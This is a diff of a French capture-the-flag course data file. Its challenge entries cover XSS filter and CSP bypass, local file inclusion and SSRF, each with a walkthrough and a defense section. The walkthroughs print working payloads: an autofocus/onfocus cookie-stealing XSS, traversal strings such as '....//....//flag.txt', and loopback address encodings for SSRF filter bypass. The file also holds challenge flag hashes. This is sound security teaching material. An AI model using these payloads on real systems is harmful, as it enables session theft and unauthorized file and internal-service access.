+            "label": "le conseiller ouvre la pétition transmise"
+          },
+          {
+            "type": "note",
+            "at": 2,
+            "label": "autofocus déclenche onfocus sans interaction",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 2,
+            "to": 1,
+            "label": "fetch /collect?c=cookie_conseiller",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "cookie visible sur /leaks",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "281b2f273e0296427b75e98ab50c4ed91c3d86b8ec97daf0be1d05b8fbe23c50",
+      "html": "<p>Challenge cible : <strong>http://localhost:5015/</strong>. Dépose une pétition, transmets-la au Conseil, et\nobserve ce qui se passe sur <code>/leaks</code>.</p>\n<h2>Résumé</h2>\n<p>Ce poste combine deux défenses qui, sur le papier, semblent sérieuses — une liste noire de motifs\ninterdits, et un en-tête <code>Content-Security-Policy</code> — et montre comment chacune peut être\nentièrement contournée quand elle est mal conçue. La leçon centrale : <strong>la présence</strong> d'une\nprotection ne dit rien de son <strong>efficacité réelle</strong>.</p>\n<h2>Sous-types</h2>\n<h3>Filtrage par liste noire (blacklist) — toujours incomplet</h3>\n<p>Le serveur refuse la publication si le contenu contient <code>&lt;script</code>, <code>onerror</code>, <code>onload</code> ou\n<code>javascript:</code>. Une liste noire ne peut, par construction, qu'énumérer ce à quoi on a pensé — elle\noublie toujours quelque chose. Ici, elle oublie <code>onfocus</code> (et une bonne vingtaine d'autres\ngestionnaires d'événements HTML).</p>\n<h3>CSP mal configurée (<code>'unsafe-inline'</code>)</h3>\n<p>Une vraie Content-Security-Policy stricte (<code>script-src 'self'</code>, sans <code>'unsafe-inline'</code>) empêcherait\nTOUT script inline de s'exécuter, contournement de filtre ou pas. Mais si <code>'unsafe-inline'</code> traîne\ndans <code>script-src</code> — souvent ajouté \"temporairement\" pour ne rien casser, puis jamais retiré — la\nCSP n'apporte plus aucune protection contre l'injection de script inline. Elle reste utile contre\nd'autres choses (chargement de script externe non listé, par exemple), mais pas contre ÇA.</p>\n<h2>1. Comprendre le filtre en l'attaquant frontalement</h2>\n<pre><code class=\"language-bash\">curl -s -X POST http://localhost:5015/petition \\\n  -d &quot;title=Test&quot; -d &quot;content=&lt;script&gt;alert(1)&lt;/script&gt;&quot;\n</code></pre>\n<p>Réponse : <code>400 Contenu refusé : motif interdit détecté par le filtre du Conseil.</code> Essaie aussi\n<code>&lt;img src=x onerror=alert(1)&gt;</code> et <code>&lt;svg onload=alert(1)&gt;</code> — même résultat. Le filtre couvre les\nvecteurs les plus connus.</p>\n<h2>2. Vérifier ce que la CSP autorise vraiment</h2>\n<pre><code class=\"language-bash\">curl -sI http://localhost:5015/ | grep -i content-security-policy\n</code></pre>\n<pre><code>Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline'; object-src 'none'; base-uri 'none'\n</code></pre>\n<p><code>object-src 'none'</code> et <code>base-uri 'none'</code> ont l'air sérieux — mais <code>script-src 'self'\n'unsafe-inline'</code> autorise explicitement le JavaScript inline. <strong>Une CSP ne protège que contre ce\nqu'elle interdit réellement</strong> : toujours la lire ligne par ligne, jamais se fier à sa seule\nprésence.</p>\n<h2>3. Trouver un gestionnaire d'événement hors-liste</h2>\n<p>La liste noire ne connaît que <code>onerror</code> et <code>onload</code>. HTML en définit des dizaines d'autres. Celui\nqui nous intéresse : <code>onfocus</code>, combiné à l'attribut <code>autofocus</code>, qui force un élément à prendre le\nfocus <strong>dès le chargement de la page</strong> — sans aucune interaction humaine, exactement ce qu'il faut\npour un bot qui se contente d'ouvrir la page :</p>\n<pre><code class=\"language-bash\">curl -s -X POST http://localhost:5015/petition \\\n  --data-urlencode &quot;title=Petition legitime&quot; \\\n  --data-urlencode 'content=&lt;input autofocus onfocus=&quot;fetch(`/collect?c=`+document.cookie)&quot;&gt;'\n</code></pre>\n<p>Cette fois, <code>201</code>/<code>200</code> : aucun motif de la liste noire n'apparaît dans le payload, et la CSP\n(<code>'unsafe-inline'</code>) laisse passer l'exécution du gestionnaire <code>onfocus</code>.</p>\n<h2>4. Transmettre au Conseil et attendre la relecture</h2>\n<pre><code class=\"language-bash\">PID=1   # l'id renvoyé par l'étape précédente\ncurl -s -X POST http://localhost:5015/submit -d &quot;petition_id=$PID&quot;\n</code></pre>\n<p>Le bot \"conseiller\" (un vrai navigateur headless, avec un cookie de session contenant le flag)\nrelit périodiquement les pétitions transmises. Quand il ouvre <code>/petition/&lt;id&gt;</code>, le champ gagne le\nfocus automatiquement, <code>onfocus</code> se déclenche, et <code>fetch()</code> envoie <code>document.cookie</code> vers\n<code>/collect</code> — exactement comme le ferait un vrai utilisateur piégé par un lien, sauf qu'ici\n<strong>aucun clic n'est nécessaire</strong>.</p>\n<h2>5. Récupérer le flag</h2>\n<pre><code class=\"language-bash\">sleep 5\ncurl -s http://localhost:5015/leaks\n</code></pre>\n<h2>6. D'autres gestionnaires d'événements \"oubliés\" classiques</h2>\n<p>Si <code>onfocus</code> avait aussi été bloqué, d'autres vecteurs hors des listes noires habituelles :</p>\n<pre><code>&lt;select autofocus onfocus=alert(1)&gt;&lt;option&gt;1&lt;/option&gt;&lt;/select&gt;\n&lt;body onpageshow=alert(1)&gt;\n&lt;marquee onstart=alert(1)&gt;texte&lt;/marquee&gt;\n&lt;video&gt;&lt;source onerror=alert(1)&gt;   (si &quot;onerror&quot; seul suffit à filtrer, ceci passe déjà le mot)\n&lt;details open ontoggle=alert(1)&gt;\n</code></pre>\n<p>C'est précisément pour cette raison qu'une liste noire de motifs est une mauvaise stratégie de\ndéfense à long terme — voir la section Défense.</p>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li><strong>Jamais de liste noire pour une sanitization HTML.</strong> Utiliser une liste <strong>blanche</strong> de balises\n  et d'attributs autorisés, via une bibliothèque dédiée (<code>bleach</code> en Python), qui refuse tout\n  attribut <code>on*</code> par construction plutôt que d'essayer de les énumérer un par un :</li>\n</ul>\n<pre><code class=\"language-python\">import bleach\ncontent = bleach.clean(content, tags=[&quot;b&quot;, &quot;i&quot;, &quot;p&quot;, &quot;br&quot;], attributes={}, strip=True)\n</code></pre>\n<ul>\n<li><strong>CSP stricte, sans <code>'unsafe-inline'</code></strong> — utiliser un nonce généré côté serveur pour les scripts\n  légitimes de la page :</li>\n</ul>\n<pre><code>Content-Security-Policy: script-src 'self' 'nonce-&lt;valeur-aléatoire-par-requête&gt;'; object-src 'none'; base-uri 'none'\n</code></pre>\n<p>Avec cette CSP, même un <code>&lt;script&gt;</code> injecté avec succès ne s'exécuterait pas : il lui manquerait\n  le nonce correct, impossible à deviner.\n- Auditer sa CSP avec un outil automatisé (ex: <a href=\"https://csp-evaluator.withgoogle.com/\">CSP Evaluator de Google</a>)\n  plutôt que de supposer qu'elle est efficace parce qu'elle existe.\n- Échapper le HTML par défaut (autoescaping Jinja2) et n'utiliser <code>| safe</code> qu'après être passé par\n  une sanitization explicite — jamais directement sur une entrée utilisateur brute.</p>"
+    },
+    {
+      "id": "lfi-easy",
+      "category": "acces",
+      "attack": "Inclusion de Fichier Local (LFI)",
+      "difficulty": "facile",
+      "app": "Le Scribe Négligent",
+      "tagline": "Un chemin absolu suffit : os.path.join oublie son dossier de base.",
+      "port": 5016,
+      "points": 75,
+      "course": "04b-lfi-facile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant",
+          "Le Scribe Négligent",
+          "Système de fichiers"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "?livre=/flag.txt",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 1,
+            "label": "os.path.join(base, '/flag.txt') -> '/flag.txt'",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 2,
+            "label": "open('/flag.txt')",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 2,
+            "to": 1,
+            "label": "contenu de /flag.txt"
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "flag affiché",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "02748c5e3d083c387b772b25e00103b424c2ae7bce200412fe348e8c55b0f66f",
+      "html": "<p>Challenge cible : <strong>http://localhost:5016/</strong>. Pas besoin de <code>../</code> sur ce poste — vraiment.</p>\n<h2>Résumé</h2>\n<p>Ce challenge illustre un piège Python très répandu et très facile à rater en relecture de code :\n<code>os.path.join(base, chemin)</code> <strong>ignore complètement <code>base</code></strong> si <code>chemin</code> est un chemin <strong>absolu</strong>\n(commence par <code>/</code>). Un développeur qui croit limiter l'accès à un dossier avec <code>os.path.join</code> se\ntrompe totalement si le second argument n'est jamais validé.</p>\n<h2>Sous-types</h2>\n<h3>Path traversal par chemin absolu (ce challenge)</h3>\n<p>Pas de <code>../</code> à empiler, pas de calcul de profondeur — juste donner le chemin absolu du fichier\nvoulu. Plus simple à comprendre et à exploiter qu'un traversal classique, mais tout aussi grave.</p>\n<h3>Path traversal relatif classique (voir <code>courses/04-lfi-path-traversal.md</code>)</h3>\n<p>La variante avec <code>../</code> empilés pour remonter l'arborescence depuis un dossier de départ relatif.</p>\n<h2>Comment ça marche</h2>\n<pre><code class=\"language-python\">&gt;&gt;&gt; import os\n&gt;&gt;&gt; os.path.join(&quot;/app/bibliotheque&quot;, &quot;almanach.txt&quot;)\n'/app/bibliotheque/almanach.txt'\n&gt;&gt;&gt; os.path.join(&quot;/app/bibliotheque&quot;, &quot;/flag.txt&quot;)\n'/flag.txt'\n</code></pre>\n<p>Le deuxième appel ne concatène RIEN : dès que le second argument commence par <code>/</code>, Python\nconsidère qu'il s'agit déjà d'un chemin absolu complet et ABANDONNE le premier argument. Ce\ncomportement est documenté, volontaire, et totalement ignoré par la plupart des développeurs qui\npensent que <code>os.path.join</code> \"sécurise\" un chemin — ce n'est absolument pas sa fonction : il ne fait\nque construire un chemin, jamais le valider.</p>\n<h2>1. Observer le fonctionnement normal</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5016/?livre=almanach.txt&quot;\n</code></pre>\n<h2>2. Lire les notes \"privées\" (décoy) — remarque l'indice qu'elles contiennent</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5016/?livre=notes-privees.txt&quot;\n</code></pre>\n<p>Le scribe garde un vrai registre scellé, mais \"à la racine de la tour\" — pas dans le dossier\nbibliothèque. Traduction technique : à la racine du système de fichiers du conteneur.</p>\n<h2>3. Donner directement un chemin absolu</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5016/?livre=/flag.txt&quot;\n</code></pre>\n<p>Aucune séquence <code>../</code> n'était nécessaire. <code>os.path.join(\"/app/bibliotheque\", \"/flag.txt\")</code>\nrenvoie directement <code>\"/flag.txt\"</code>, et le fichier est ouvert tel quel.</p>\n<h2>4. Les messages d'erreur confirment le chemin réellement tenté</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5016/?livre=nimportequoi.txt&quot;\n</code></pre>\n<p>Le message affiche le chemin complet tenté par le serveur (<code>/app/bibliotheque/nimportequoi.txt</code>)\n— une fuite d'information précieuse pour confirmer où tu te trouves avant de viser <code>/flag.txt</code>.</p>\n<h2>5. Pourquoi ce piège est si fréquent en vrai</h2>\n<pre><code class=\"language-python\"># Ce code SEMBLE limiter l'accès à UPLOAD_DIR... mais ne le fait pas du tout :\ndef get_file(name):\n    path = os.path.join(UPLOAD_DIR, name)\n    return open(path).read()\n</code></pre>\n<p>Ce pattern apparaît dans énormément de code réel — gestion de fichiers uploadés, téléchargement de\nrapports, lecture de templates personnalisés. Le réflexe à avoir, autant en attaque qu'en relecture\nde code défensive : <strong><code>os.path.join</code> avec un deuxième argument non contrôlé n'empêche jamais de\nsortir du dossier prévu — ni avec <code>../</code>, ni avec un chemin absolu.</strong></p>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li>Après avoir construit le chemin, le <strong>résoudre</strong> (<code>os.path.realpath</code>) et vérifier qu'il reste\n  bien sous le dossier autorisé — c'est la seule vérification fiable :</li>\n</ul>\n<pre><code class=\"language-python\">import os\nbase = os.path.realpath(&quot;/app/bibliotheque&quot;)\ntarget = os.path.realpath(os.path.join(base, livre))\nif not target.startswith(base + os.sep):\n    return &quot;Accès refusé&quot;, 400\n</code></pre>\n<ul>\n<li>Encore mieux : refuser d'emblée toute entrée contenant <code>/</code> ou commençant par <code>/</code>, puisqu'un nom\n  de fichier légitime n'en a jamais besoin — une liste blanche de noms de fichiers autorisés reste\n  la solution la plus sûre (voir <code>courses/04-lfi-path-traversal.md</code>, section Défense).</li>\n<li>Ne jamais supposer qu'une fonction utilitaire de construction de chemin (<code>os.path.join</code>,\n  équivalents dans d'autres langages) offre une quelconque garantie de sécurité : elle ne fait que\n  manipuler des chaînes de caractères.</li>\n</ul>"
+    },
+    {
+      "id": "lfi-hard",
+      "category": "acces",
+      "attack": "Inclusion de Fichier Local (LFI)",
+      "difficulty": "difficile",
+      "app": "L'Archiviste Méfiant",
+      "tagline": "Un filtre anti-traversal qui ne repasse jamais sur son propre résultat.",
+      "port": 5017,
+      "points": 275,
+      "course": "04c-lfi-difficile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant",
+          "L'Archiviste Méfiant",
+          "Système de fichiers"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "?doc=....//....//flag.txt",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 1,
+            "label": "replace('../','') en une passe -> '../../flag.txt'",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 2,
+            "label": "open('/app/archives/../../flag.txt')",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 2,
+            "to": 1,
+            "label": "contenu de /flag.txt"
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "flag affiché",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "7f7e2c13691960cd7da67ce5d61b617b2cade897508ad315a045fe8fb8a8205c",
+      "html": "<p>Challenge cible : <strong>http://localhost:5017/</strong>. Cette fois, une vraie tentative de filtrage est en\nplace — mais elle a un angle mort précis.</p>\n<h2>Résumé</h2>\n<p>Ce poste empile deux protections qui semblent raisonnables sur le papier : une liste blanche\nd'extension (<code>.txt</code> uniquement) et un filtre anti-traversal qui retire les séquences <code>../</code>. Les\ndeux ont un défaut distinct, et il faut comprendre pourquoi chacune échoue pour progresser.</p>\n<h2>Sous-types</h2>\n<h3>Liste blanche d'extension — ne protège que la destination, pas le chemin</h3>\n<p>Vérifier que le nom se termine par <code>.txt</code> ne dit RIEN sur les dossiers traversés pour y arriver.\nSi le fichier visé se termine déjà par l'extension autorisée (ce qui est le cas ici), cette\nvérification ne bloque absolument rien.</p>\n<h3>Filtre anti-traversal en une seule passe — le piège classique</h3>\n<p>Le code retire <code>../</code> avec un simple <code>.replace(\"../\", \"\")</code>. Problème : cette opération ne s'exécute\n<strong>qu'une seule fois</strong>, pas en boucle. Si la chaîne contient des points et barres superposés, le\nretrait d'un <code>../</code> peut en \"reconstituer\" un nouveau juste à côté — c'est déjà mentionné en passant\ndans <code>courses/04-lfi-path-traversal.md</code>, ce poste te fait le prouver toi-même.</p>\n<h2>1. Vérifier que les protections sont bien là</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5017/?doc=../../flag.txt&quot;\n</code></pre>\n<p>Le document est \"introuvable\" : le <code>../../</code> a bien été retiré par le filtre avant l'ouverture du\nfichier.</p>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5017/?doc=../../flag&quot;\n</code></pre>\n<p>Sans l'extension <code>.txt</code>, c'est carrément rejeté par la liste blanche, avant même d'essayer d'ouvrir\nquoi que ce soit.</p>\n<h2>2. Comprendre précisément ce que fait le filtre</h2>\n<p>En Python, <code>\"....// \".replace(\"../\", \"\")</code> ne s'exécute qu'une fois sur toute la chaîne — il cherche\net retire chaque occurrence de <code>../</code> trouvée, <strong>mais ne revérifie jamais le résultat après coup</strong>.\nTeste ce raisonnement toi-même :</p>\n<pre><code class=\"language-bash\">python3 -c &quot;print('....//....//flag.txt'.replace('../', ''))&quot;\n# -&gt; ../../flag.txt\n</code></pre>\n<p>En doublant les points et les barres, on reconstruit exactement la séquence de traversal visée,\nUNE FOIS le filtre appliqué. Le filtre croit avoir nettoyé la chaîne ; en réalité, il vient de la\nfabriquer.</p>\n<h2>3. Exploiter le contournement</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5017/?doc=....//....//flag.txt&quot;\n</code></pre>\n<p>Cette chaîne : (1) se termine par <code>.txt</code> → passe la liste blanche, (2) après le retrait de ses deux\noccurrences de <code>../</code>, redevient <code>../../flag.txt</code> → remonte de <code>/app/archives</code> à la racine du\nconteneur et lit <code>/flag.txt</code>.</p>\n<h2>4. Généraliser le principe</h2>\n<p>Ce même raisonnement s'applique à n'importe quel filtre qui <strong>retire</strong> un motif sans reboucler\njusqu'à stabilité :</p>\n<pre><code>....//                  -&gt;  ../          (le cas de ce challenge)\n..././                  -&gt;  ../          (variante avec un point intercalé)\n..;/                    -&gt;  parfois interprété comme ../ par certains serveurs Java/Tomcat\n</code></pre>\n<p>La règle générale : si tu vois un filtre qui <em>retire</em> une sous-chaîne dangereuse, demande-toi\ntoujours s'il reboucle jusqu'à ce que plus aucune occurrence ne subsiste, ou s'il ne fait qu'un\nseul passage.</p>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li>Ne jamais nettoyer une entrée en <strong>retirant</strong> un motif : nettoyer en <strong>validant</strong> le résultat\n  final à la place. La bonne approche reste la résolution de chemin + vérification de préfixe,\n  déjà vue dans les deux autres postes LFI :</li>\n</ul>\n<pre><code class=\"language-python\">import os\nbase = os.path.realpath(&quot;/app/archives&quot;)\ntarget = os.path.realpath(os.path.join(base, doc))\nif not target.startswith(base + os.sep):\n    return &quot;Accès refusé&quot;, 400\n</code></pre>\n<p>Cette approche ne se laisse pas tromper par le dédoublement de motifs, parce qu'elle ne regarde\n  jamais la CHAÎNE de caractères — elle regarde le CHEMIN RÉEL, une fois tous les <code>..</code> résolus par\n  le système de fichiers lui-même.\n- Si un filtre par retrait de motif est malgré tout utilisé (déconseillé), le faire tourner en\n  boucle jusqu'à ce qu'une passe supplémentaire ne change plus rien :</p>\n<pre><code class=\"language-python\">while &quot;../&quot; in name:\n    name = name.replace(&quot;../&quot;, &quot;&quot;)\n</code></pre>\n<p>(Cette version corrigée serait déjà bien plus solide — mais la résolution de chemin réelle reste\n  la seule méthode réellement fiable.)\n- Une liste blanche d'extension est une bonne pratique complémentaire, mais ne doit jamais être\n  confondue avec une protection contre le traversal : ce sont deux problèmes différents.</p>"
+    },
+    {
+      "id": "ssrf-easy",
+      "category": "acces",
+      "attack": "SSRF (Server-Side Request Forgery)",
+      "difficulty": "facile",
+      "app": "Le Portier Distrait",
+      "tagline": "127.0.0.1 ne veut jamais dire \"protégé\" — juste \"cette même machine\".",
+      "port": 5018,
+      "points": 75,
+      "course": "05b-ssrf-facile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant",
+          "Le Portier Distrait",
+          "Panneau admin (127.0.0.1)"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "?url=http://127.0.0.1:5001/admin",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 2,
+            "label": "requête sortante vers la boucle locale",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 2,
+            "label": "pensait être protégé par 127.0.0.1 seul",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 2,
+            "to": 1,
+            "label": "contenu du panneau admin, flag inclus"
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "flag affiché",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "c13c4280d5fc7ac079da406791381a73ecc0e7302a8a349fd92c9df559946de1",
+      "html": "<p>Challenge cible : <strong>http://localhost:5018/</strong>. Pas besoin de connaître un autre service Docker ici\n— juste un réflexe à avoir : \"127.0.0.1\", c'est toujours la machine qui exécute le code.</p>\n<h2>Résumé</h2>\n<p>C'est l'exemple le plus classique et le plus répandu de SSRF : une fonctionnalité qui récupère une\nURL fournie par l'utilisateur, côté serveur, sans aucune restriction. L'attaquant la détourne pour\natteindre un service qu'on croyait protégé simplement parce qu'il écoute sur <code>127.0.0.1</code> (la\nboucle locale) plutôt que sur une adresse publique.</p>\n<h2>Sous-types</h2>\n<h3>SSRF vers un service local (<code>127.0.0.1</code>) — ce challenge</h3>\n<p>Le cas le plus simple : le service cible tourne SUR LA MÊME MACHINE (ou le même conteneur) que\nl'application vulnérable. \"Protégé\" par la seule adresse <code>127.0.0.1</code>, il est en réalité totalement\naccessible depuis n'importe quel code qui s'exécute sur cette machine — y compris la\nfonctionnalité d'aperçu d'URL elle-même.</p>\n<h3>SSRF vers un service réseau interne (voir \"Le Héraut Naïf\")</h3>\n<p>Variante où la cible est un AUTRE service, sur un AUTRE hôte du réseau interne (ici, un autre\nconteneur Docker) — il faut en connaître ou deviner le nom/l'adresse, une étape de reconnaissance\nen plus.</p>\n<h2>Comment ça marche</h2>\n<pre><code class=\"language-python\">url = request.args.get(&quot;url&quot;)\nresp = requests.get(url)   # VULNERABLE: aucune restriction de schéma ni d'hôte\n</code></pre>\n<p>Le serveur fait la requête HTTP <strong>lui-même</strong>, avec SES PROPRES droits réseau — qui incluent\ntoujours, par définition, l'accès à sa propre boucle locale (<code>127.0.0.1</code> / <code>localhost</code>).</p>\n<h2>1. Usage normal</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5018/?url=http://example.com&quot;\n</code></pre>\n<h2>2. Repérer l'indice</h2>\n<pre><code class=\"language-bash\">curl -s http://localhost:5018/robots.txt\n</code></pre>\n<p>Une entrée <code>Disallow</code> pointe vers <code>http://127.0.0.1:5001/admin</code> — un panneau d'administration que\nquelqu'un préférerait garder discret.</p>\n<h2>3. Exploiter</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5018/?url=http://127.0.0.1:5001/admin&quot;\n</code></pre>\n<p>Le serveur va chercher cette URL <strong>depuis lui-même</strong> : <code>127.0.0.1</code> désigne alors le conteneur qui\nexécute l'application vulnérable, pas la machine de l'attaquant. Le panneau d'administration,\npourtant jamais exposé au host (aucun port publié dans <code>docker-compose.yml</code> pour ce port-là),\nrépond — et renvoie le flag.</p>\n<h2>4. Pourquoi \"127.0.0.1\" n'est jamais une protection</h2>\n<p><code>127.0.0.1</code> ne signifie pas \"privé\" ou \"sécurisé\" — ça signifie uniquement \"cette même machine,\nquel que soit le code qui pose la question\". Un développeur qui fait tourner un service\nd'administration sur <code>127.0.0.1</code> pour \"le garder interne\" oublie souvent qu'un SSRF ailleurs dans\nla même application réseau (même simplement une fonctionnalité de preview, de webhook, de\ngénération de PDF, de vérification d'URL...) parle avec les mêmes droits que n'importe quel autre\nprocess de cette machine.</p>\n<h2>5. Variantes d'adresses à tester en vrai (le serveur cible peut filtrer certaines formes)</h2>\n<pre><code>http://127.0.0.1/admin\nhttp://localhost/admin\nhttp://0.0.0.0/admin\nhttp://[::1]/admin                    (IPv6 loopback)\nhttp://0177.0.0.1/admin               (notation octale)\nhttp://2130706433/admin               (127.0.0.1 en entier décimal)\n</code></pre>\n<p>Sur ce challenge, aucun filtre n'existe — la forme la plus simple suffit. Garde ces variantes en\ntête pour le poste \"Le Portier Soupçonneux\", où un filtre bloque justement la forme la plus\névidente.</p>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li>Jamais de confiance dans une adresse réseau pour faire office de contrôle d'accès : un service\n  interne doit être protégé par une <strong>authentification réelle</strong> (clé API, mTLS, réseau isolé au\n  niveau infrastructure), pas par la simple convention <code>127.0.0.1</code>.</li>\n<li>Si une fonctionnalité doit récupérer des URL fournies par l'utilisateur, filtrer en LISTE\n  BLANCHE de domaines/IP autorisés, jamais en liste noire :</li>\n</ul>\n<pre><code class=\"language-python\">import ipaddress, socket\nfrom urllib.parse import urlparse\n\ndef is_safe_url(url):\n    host = urlparse(url).hostname\n    try:\n        ip = ipaddress.ip_address(socket.gethostbyname(host))\n    except Exception:\n        return False\n    return not (ip.is_private or ip.is_loopback or ip.is_link_local or ip.is_reserved)\n</code></pre>\n<ul>\n<li>Désactiver les redirections automatiques (<code>allow_redirects=False</code>) dans le client HTTP du\n  serveur, pour empêcher un serveur distant de rediriger la requête vers une cible interne après\n  coup.</li>\n<li>Isoler réellement les services d'administration au niveau réseau (pare-feu, réseau Docker\n  séparé) plutôt que de compter sur une adresse d'écoute pour faire ce travail.</li>\n</ul>"
+    },
+    {
+      "id": "ssrf-hard",
+      "category": "acces",
+      "attack": "SSRF (Server-Side Request Forgery)",
+      "difficulty": "difficile",
+      "app": "Le Portier Soupçonneux",
+      "tagline": "Une liste noire bloque le nom connu du service — pas son alias hérité.",
+      "port": 5019,
+      "points": 300,
+      "course": "05c-ssrf-difficile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant",
+          "Le Portier Soupçonneux",
+          "Service interne"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "?url=http://ssrf-hard-internal:5000/... (nom bloqué)"
+          },
+          {
+            "type": "note",
+            "at": 1,
+            "label": "liste noire : refusé"
+          },
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "?url=http://legacy-api-gateway:5000/internal/flag (alias)",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 1,
+            "label": "l'alias ne figure pas dans la liste noire",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 2,
+            "label": "requête sortante vers le même service, autre nom",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 2,
+            "to": 1,
+            "label": "flag"
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "flag affiché",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "68f99f2665dff62daa8bcedcd6e0320ce16fd0b7529212a509ebba71ea8fd7bd",
+      "html": "<p>Challenge cible : <strong>http://localhost:5019/</strong>. Cette fois, une vraie protection réseau existe.</p>\n<h2>Résumé</h2>\n<p>Contrairement aux deux autres postes SSRF, ce service filtre activement les hôtes dangereux :\n<code>internal</code>, <code>127.0.0.1</code>, <code>localhost</code>, <code>169.254</code>, <code>0.0.0.0</code>, et le nom exact du service interne sont\ntous bloqués. Le problème n'est pas l'absence de protection, mais sa nature : une <strong>liste noire</strong>\nde noms d'hôte ne peut bloquer que ce qu'elle connaît — et un service peut être joignable sous\n<strong>plusieurs noms</strong>.</p>\n<h2>Sous-types</h2>\n<h3>Contournement de liste noire par alias réseau (ce challenge)</h3>\n<p>Le service cible a été renommé un jour, mais son ancien nom DNS a été conservé \"pour ne rien\ncasser\" chez d'éventuels clients internes qui s'en servaient encore — un cas extrêmement courant\nen entreprise. La liste noire, mise à jour pour le nouveau nom, ignore totalement l'ancien.</p>\n<h3>Autres contournements de liste noire d'hôte (connaissances générales, non applicables tels</h3>\n<p>quels ici, mais à connaître)\n- Encodage de l'adresse IP : décimal (<code>2130706433</code> = <code>127.0.0.1</code>), octal (<code>0177.0.0.1</code>), hex\n  (<code>0x7f.0.0.1</code>), ou mélangé (<code>127.1</code>, forme courte équivalente à <code>127.0.0.1</code>).\n- IPv6 : <code>[::1]</code> est l'équivalent loopback de <code>127.0.0.1</code>, souvent oublié dans une liste noire\n  pensée uniquement en IPv4.\n- DNS rebinding : un nom de domaine public dont la résolution DNS change entre le moment de la\n  vérification et le moment de la requête réelle (la liste noire valide une IP publique, puis le\n  DNS change de réponse juste avant l'appel réel).\n- Redirection HTTP : une URL publique autorisée qui répond par un <code>302 Found</code> vers une adresse\n  interne — si le client HTTP suit les redirections automatiquement, le filtre initial est contourné.</p>\n<h2>1. Confirmer que le filtre fonctionne</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5019/?url=http://ssrf-hard-internal:5000/internal/flag&quot;\n# -&gt; &quot;Hôte bloqué par la politique de sécurité réseau.&quot;\ncurl -s &quot;http://localhost:5019/?url=http://127.0.0.1:5000/internal/flag&quot;\n# -&gt; bloqué aussi\n</code></pre>\n<p>Le filtre réagit bien dès qu'il reconnaît un nom ou motif qu'il surveille.</p>\n<h2>2. Chercher un deuxième chemin vers la même ressource</h2>\n<p>En reconnaissance réseau réelle (DNS interne, fichiers de configuration, anciens tickets\nd'infrastructure, outils de service discovery comme Consul), on découvrirait qu'un service peut\nposséder plusieurs alias DNS simultanés sur le même réseau. Ici, l'indice est donné directement\ndans le cours : le service interne répond aussi sous le nom <code>legacy-api-gateway</code>, conservé après\nun renommage.</p>\n<h2>3. Exploiter via l'alias non filtré</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5019/?url=http://legacy-api-gateway:5000/internal/flag&quot;\n</code></pre>\n<p><code>legacy-api-gateway</code> ne contient aucun des motifs de la liste noire (<code>internal</code>, <code>127.0.0.1</code>,\n<code>localhost</code>, <code>169.254</code>, <code>0.0.0.0</code>, <code>ssrf-hard-internal</code>) — la requête passe, atteint EXACTEMENT le\nmême service que celui bloqué à l'étape 1, et renvoie le flag.</p>\n<h2>4. Pourquoi ce scénario est si réaliste</h2>\n<p>Dans une vraie infrastructure :\n- Un service migré garde souvent son ancien nom DNS en <code>CNAME</code> pour ne pas casser d'intégrations\n  oubliées.\n- Un même service peut être exposé sous plusieurs noms pour des raisons de load-balancing, de\n  migration progressive, ou simplement d'historique d'équipe.\n- Les équipes sécurité qui maintiennent une liste noire de noms d'hôte la mettent rarement à jour\n  en même temps que les équipes infra 